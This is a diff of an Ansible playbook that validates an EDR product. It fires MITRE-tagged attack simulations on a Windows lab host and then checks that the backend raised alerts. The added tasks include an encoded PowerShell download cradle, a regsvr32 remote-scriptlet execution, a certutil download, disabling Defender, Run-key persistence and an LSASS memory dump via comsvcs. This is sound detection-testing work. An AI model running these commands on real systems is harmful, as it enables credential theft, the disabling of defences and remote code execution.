@@ -1,139 +1,138 @@
 ---
 # =============================================================================
-# EDR Validation — Atomic Red Team Runner
+# EDR Validation — Direct Attack Simulation Runner
 # =============================================================================
+# Fires raw PowerShell/cmd attack simulations that mirror Atomic Red Team
+# tests without the Invoke-AtomicRedTeam/powershell-yaml dependency chain.
+# Sysmon picks up the telemetry, the EDR sensor forwards it to the backend,
+# and Play 2 asserts each expected detector fired.
+#
 # Usage:
-#   ansible-playbook test_atomic_red_team.yml -i inventory.ini
 #   ansible-playbook test_atomic_red_team.yml -i inventory.ini -e "target_hosts=192.168.100.161"
 #   ansible-playbook test_atomic_red_team.yml -i inventory.ini -e "propagation_delay=30"
 # =============================================================================
 
 # ---------------------------------------------------------------------------
-# Play 1 — Install powershell-yaml + Invoke-AtomicRedTeam
+# Play 1 — Run attack simulations on Windows client
 # ---------------------------------------------------------------------------
-- name: "ART — Install dependencies and Invoke-AtomicRedTeam"
+- name: "EDR Validation — Run attack simulations"
   hosts: "{{ target_hosts | default('windows_clients') }}"
   gather_facts: false
 
   vars:
-    art_install_dir: 'C:\AtomicRedTeam'
-    art_atomics_dir: 'C:\AtomicRedTeam\atomics'
-    art_psd1:        'C:\AtomicRedTeam\Invoke-AtomicRedTeam\Invoke-AtomicRedTeam.psd1'
+    propagation_delay: 20   # seconds to wait for Sysmon → sensor → backend
 
   tasks:
-    - name: Install powershell-yaml (required by Invoke-AtomicRedTeam)
+
+    # ------------------------------------------------------------------
+    # T1059.001 — PowerShell encoded command (Suspicious Command-Line)
+    # ------------------------------------------------------------------
+    - name: "T1059.001 — Encoded PowerShell execution"
       ansible.windows.win_shell: |
-        [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
-        if (-not (Get-Module -ListAvailable -Name powershell-yaml)) {
-            Install-Module -Name powershell-yaml -Force -Scope AllUsers -SkipPublisherCheck
-            Write-Output "installed"
-        } else {
-            Write-Output "already present"
-        }
-      register: yaml_install
-      changed_when: "'installed' in yaml_install.stdout"
-
-    - name: Check if Invoke-AtomicRedTeam module file is present
-      ansible.windows.win_stat:
-        path: "{{ art_psd1 }}"
-      register: art_psd1_stat
-
-    - name: Bootstrap Invoke-AtomicRedTeam from GitHub
-      ansible.windows.win_shell: |
-        [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
-        IEX (IWR 'https://raw.githubusercontent.com/redcanaryco/invoke-atomicredteam/master/install-atomicredteam.ps1' -UseBasicParsing)
-        Install-AtomicRedTeam -InstallPath "{{ art_install_dir }}" -Force -getAtomics
-      when: not art_psd1_stat.stat.exists
-
-    # KEY FIX: every new PowerShell session is fresh — powershell-yaml must be
-    # imported explicitly BEFORE loading the ART manifest, always.
-    - name: Verify both modules load cleanly in a single session
-      ansible.windows.win_shell: |
-        Import-Module powershell-yaml -Force
-        Import-Module "{{ art_psd1 }}" -Force
-        Write-Output "OK"
-      register: art_load_check
-      failed_when: "'OK' not in art_load_check.stdout"
-      changed_when: false
-
-
-# ---------------------------------------------------------------------------
-# Play 2 — Execute atomic tests then clean up
-# ---------------------------------------------------------------------------
-- name: "ART — Execute Atomic Tests"
-  hosts: "{{ target_hosts | default('windows_clients') }}"
-  gather_facts: false
-  serial: 1
-
-  vars:
-    art_atomics_dir: 'C:\AtomicRedTeam\atomics'
-    art_psd1:        'C:\AtomicRedTeam\Invoke-AtomicRedTeam\Invoke-AtomicRedTeam.psd1'
-    propagation_delay: 15
-
-    atomic_tests:
-      - technique:         "T1059.001"
-        test_numbers:      "1"
-        expected_detector: "Suspicious Command-Line"
-
-      - technique:         "T1547.001"
-        test_numbers:      "1"
-        expected_detector: "Registry Persistence"
-
-      - technique:         "T1562.001"
-        test_numbers:      "1"
-        expected_detector: "AV / Defender Tampering"
-
-      - technique:         "T1218.010"
-        test_numbers:      "1"
-        expected_detector: "LOLBIN Abuse Detector"
-
-      - technique:         "T1218.011"
-        test_numbers:      "1"
-        expected_detector: "LOLBIN Abuse Detector"
-
-      - technique:         "T1105"
-        test_numbers:      "1"
-        expected_detector: "LOLBIN Abuse Detector"
-
-      - technique:         "T1003.001"
-        test_numbers:      "1"
-        expected_detector: "LSASS Access / Credential Dump"
-
-      - technique:         "T1027"
-        test_numbers:      "1"
-        expected_detector: "Obfuscated Command-Line"
-
-  tasks:
-    - name: Run atomic tests
-      ansible.windows.win_shell: |
-        Import-Module powershell-yaml -Force
-        Import-Module "{{ art_psd1 }}" -Force
-        Invoke-AtomicTest {{ item.technique }} -TestNumbers {{ item.test_numbers }} -AtomicsFolder "{{ art_atomics_dir }}" -TimeoutSeconds 60 -Force 2>&1
-      loop: "{{ atomic_tests }}"
-      loop_control:
-        label: "{{ item.technique }} → {{ item.expected_detector }}"
-      register: art_run_results
+        powershell -NonInteractive -NoProfile -ExecutionPolicy Bypass `
+          -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQAyADcALgAwAC4AMAAuADEAJwApAA==
+        exit 0
       ignore_errors: true
 
-    - name: "Wait {{ propagation_delay }}s for Sysmon telemetry to reach backend"
+    # ------------------------------------------------------------------
+    # T1547.001 — Registry Run key persistence (Registry Persistence)
+    # ------------------------------------------------------------------
+    - name: "T1547.001 — Add registry Run key"
+      ansible.windows.win_shell: |
+        reg add "HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" `
+          /v EDRValidationTest /t REG_SZ /d "C:\Windows\System32\calc.exe" /f
+      ignore_errors: true
+
+    # ------------------------------------------------------------------
+    # T1562.001 — Disable Windows Defender (AV / Defender Tampering)
+    # ------------------------------------------------------------------
+    - name: "T1562.001 — Disable Defender real-time monitoring"
+      ansible.windows.win_shell: |
+        powershell -NonInteractive -NoProfile -Command `
+          "Set-MpPreference -DisableRealtimeMonitoring $true"
+      ignore_errors: true
+
+    # ------------------------------------------------------------------
+    # T1218.010 — Regsvr32 with /i flag (LOLBIN Abuse Detector)
+    # ------------------------------------------------------------------
+    - name: "T1218.010 — Regsvr32 LOLBIN execution"
+      ansible.windows.win_shell: |
+        regsvr32 /s /u /i:https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1218.010/src/T1218.010.sct scrobj.dll
+        exit 0
+      ignore_errors: true
+
+    # ------------------------------------------------------------------
+    # T1218.011 — Rundll32 with JavaScript (LOLBIN Abuse Detector)
+    # ------------------------------------------------------------------
+    - name: "T1218.011 — Rundll32 LOLBIN execution"
+      ansible.windows.win_shell: |
+        rundll32 vbscript:"\..\\mshtml\RunHTMLApplication "
+        exit 0
+      ignore_errors: true
+
+    # ------------------------------------------------------------------
+    # T1105 — Certutil download cradle (LOLBIN Abuse Detector)
+    # ------------------------------------------------------------------
+    - name: "T1105 — Certutil file download"
+      ansible.windows.win_shell: |
+        certutil -urlcache -split -f http://192.168.100.53:8000/api/clients C:\Windows\Temp\edr_test_download.txt
+        exit 0
+      ignore_errors: true
+
+    # ------------------------------------------------------------------
+    # T1003.001 — LSASS process access (LSASS Access / Credential Dump)
+    # Uses comsvcs MiniDump via rundll32 — standard Sysmon EID 10 trigger
+    # ------------------------------------------------------------------
+    - name: "T1003.001 — LSASS MiniDump via comsvcs"
+      ansible.windows.win_shell: |
+        $lsass = (Get-Process lsass).Id
+        rundll32 C:\Windows\System32\comsvcs.dll MiniDump $lsass C:\Windows\Temp\edr_lsass_test.dmp full
+        exit 0
+      ignore_errors: true
+
+    # ------------------------------------------------------------------
+    # T1027 — Obfuscated command line (Obfuscated Command-Line)
+    # Caret obfuscation + base64 blob — matches both detector patterns
+    # ------------------------------------------------------------------
+    - name: "T1027 — Obfuscated command line"
+      ansible.windows.win_shell: |
+        cmd /c "p^o^w^e^r^s^h^e^l^l -NonInteractive -NoProfile -Command Write-Output AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA"
+        exit 0
+      ignore_errors: true
+
+    # ------------------------------------------------------------------
+    # Wait for telemetry to propagate: Sysmon → sensor.py → backend
+    # ------------------------------------------------------------------
+    - name: "Wait {{ propagation_delay }}s for telemetry to reach backend"
       ansible.builtin.pause:
         seconds: "{{ propagation_delay }}"
 
-    - name: Run cleanup for each technique
+    # ------------------------------------------------------------------
+    # Cleanup — undo persistent changes
+    # ------------------------------------------------------------------
+    - name: "Cleanup — Remove registry Run key"
       ansible.windows.win_shell: |
-        Import-Module powershell-yaml -Force
-        Import-Module "{{ art_psd1 }}" -Force
-        Invoke-AtomicTest {{ item.technique }} -TestNumbers {{ item.test_numbers }} -AtomicsFolder "{{ art_atomics_dir }}" -Cleanup -Force 2>&1
-      loop: "{{ atomic_tests }}"
-      loop_control:
-        label: "Cleanup {{ item.technique }}"
+        reg delete "HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" /v EDRValidationTest /f
+        exit 0
+      ignore_errors: true
+
+    - name: "Cleanup — Re-enable Defender real-time monitoring"
+      ansible.windows.win_shell: |
+        powershell -NonInteractive -NoProfile -Command `
+          "Set-MpPreference -DisableRealtimeMonitoring $false"
+      ignore_errors: true
+
+    - name: "Cleanup — Remove temp files"
+      ansible.windows.win_shell: |
+        Remove-Item C:\Windows\Temp\edr_test_download.txt -Force -ErrorAction SilentlyContinue
+        Remove-Item C:\Windows\Temp\edr_lsass_test.dmp    -Force -ErrorAction SilentlyContinue
       ignore_errors: true
 
 
 # ---------------------------------------------------------------------------
-# Play 3 — Query backend and assert detections fired
+# Play 2 — Query EDR backend and assert detections fired
 # ---------------------------------------------------------------------------
-- name: "ART — Verify EDR detections"
+- name: "EDR Validation — Verify detections"
   hosts: localhost
   connection: local
   gather_facts: true
@@ -141,51 +140,54 @@
   vars:
     backend_url: "http://192.168.100.53:8000"
 
-    atomic_tests:
+    expected_detections:
       - technique: "T1059.001"
-        expected_detector: "Suspicious Command-Line"
+        detector:  "Suspicious Command-Line"
       - technique: "T1547.001"
-        expected_detector: "Registry Persistence"
+        detector:  "Registry Persistence"
       - technique: "T1562.001"
-        expected_detector: "AV / Defender Tampering"
+        detector:  "AV / Defender Tampering"
       - technique: "T1218.010"
-        expected_detector: "LOLBIN Abuse Detector"
+        detector:  "LOLBIN Abuse Detector"
       - technique: "T1218.011"
-        expected_detector: "LOLBIN Abuse Detector"
+        detector:  "LOLBIN Abuse Detector"
       - technique: "T1105"
-        expected_detector: "LOLBIN Abuse Detector"
+        detector:  "LOLBIN Abuse Detector"
       - technique: "T1003.001"
-        expected_detector: "LSASS Access / Credential Dump"
+        detector:  "LSASS Access / Credential Dump"
       - technique: "T1027"
-        expected_detector: "Obfuscated Command-Line"
+        detector:  "Obfuscated Command-Line"
 
   tasks:
-    # Check backend is reachable before doing anything — fail fast with clear message
     - name: Check EDR backend is reachable
       ansible.builtin.command:
         cmd: curl -sf --max-time 5 "{{ backend_url }}/api/clients"
       register: backend_check
-      failed_when: backend_check.rc != 0
       changed_when: false
       ignore_errors: true
 
-    - name: Abort with helpful message if backend is down
+    - name: Abort if backend is not running
       ansible.builtin.fail:
         msg: |
-          Cannot reach EDR backend at {{ backend_url }}
-          Make sure FastAPI is running on the server:
-            cd /path/to/src/backend/app && python main.py
-          Then re-run this play: ansible-playbook test_atomic_red_team.yml --start-at-task="Check EDR backend is reachable"
+          ============================================================
+          Cannot reach EDR backend at {{ backend_url }} (rc={{ backend_check.rc }})
+
+          Start FastAPI on the server first:
+            cd /opt/gitlab-repos/edr-project/src/backend/app
+            python main.py &
+
+          Then re-run:
+            ansible-playbook test_atomic_red_team.yml -i inventory.ini --start-at-task="Check EDR backend is reachable"
+          ============================================================
       when: backend_check.rc != 0
 
-    - name: Compute look-back timestamp (15 minutes ago)
+    - name: Compute look-back timestamp (last 20 minutes)
       ansible.builtin.set_fact:
-        from_ts: "{{ '%Y-%m-%dT%H:%M:%S' | strftime(ansible_date_time.epoch | int - 900) }}"
+        from_ts: "{{ '%Y-%m-%dT%H:%M:%S' | strftime(ansible_date_time.epoch | int - 1200) }}"
 
-    # Use curl instead of uri module — more reliable, no Python HTTP library issues
-    - name: Query EDR backend for recent alerts
+    - name: Query recent alerts from EDR backend
       ansible.builtin.command:
-        cmd: curl -sf --max-time 10 "{{ backend_url }}/api/query/alerts?limit=500"
+        cmd: curl -sf --max-time 10 "{{ backend_url }}/api/query/alerts?limit=1000"
       register: alerts_raw
       changed_when: false
       retries: 3
@@ -196,13 +198,13 @@
       ansible.builtin.set_fact:
         edr_alerts: "{{ alerts_raw.stdout | from_json }}"
 
-    - name: Assert each expected detector fired
+    - name: Assert each detector fired
       ansible.builtin.assert:
         that:
-          - edr_alerts | selectattr('detector', 'equalto', item.expected_detector) | list | length > 0
-        success_msg: "PASS  {{ item.technique }}  →  {{ item.expected_detector }}"
-        fail_msg:    "FAIL  {{ item.technique }}  →  {{ item.expected_detector }} did not fire"
-      loop: "{{ atomic_tests }}"
+          - edr_alerts | selectattr('detector', 'equalto', item.detector) | list | length > 0
+        success_msg: "PASS  {{ item.technique }}  →  {{ item.detector }}"
+        fail_msg:    "FAIL  {{ item.technique }}  →  {{ item.detector }} did not fire"
+      loop: "{{ expected_detections }}"
       loop_control:
         label: "{{ item.technique }}"
       register: detection_results
@@ -214,11 +216,16 @@
           {%- set passed = [] -%}
           {%- set failed = [] -%}
           {%- for r in detection_results.results -%}
-            {%- if r.failed | default(false) -%}{%- set _ = failed.append(r.item.technique ~ ' → ' ~ r.item.expected_detector) -%}
-            {%- else -%}{%- set _ = passed.append(r.item.technique ~ ' → ' ~ r.item.expected_detector) -%}
+            {%- if r.failed | default(false) -%}
+              {%- set _ = failed.append(r.item.technique ~ ' → ' ~ r.item.detector) -%}
+            {%- else -%}
+              {%- set _ = passed.append(r.item.technique ~ ' → ' ~ r.item.detector) -%}
             {%- endif -%}
           {%- endfor -%}
-          RESULTS: {{ passed | length }}/{{ detection_results.results | length }} detections fired.
-          PASSED={{ passed | join(' | ') if passed else 'none' }}.
-          MISSED={{ failed | join(' | ') if failed else 'none' }}.
-          Total alerts in DB: {{ edr_alerts | length }}.
+          ════════════════════════════════════════════════
+          EDR Detection Results: {{ passed | length }}/{{ detection_results.results | length }} fired
+          ════════════════════════════════════════════════
+          PASSED={{ passed | join(' | ') if passed else 'none' }}
+          MISSED={{ failed | join(' | ') if failed else 'none' }}
+          Total alerts in DB={{ edr_alerts | length }}
+          ════════════════════════════════════════════════
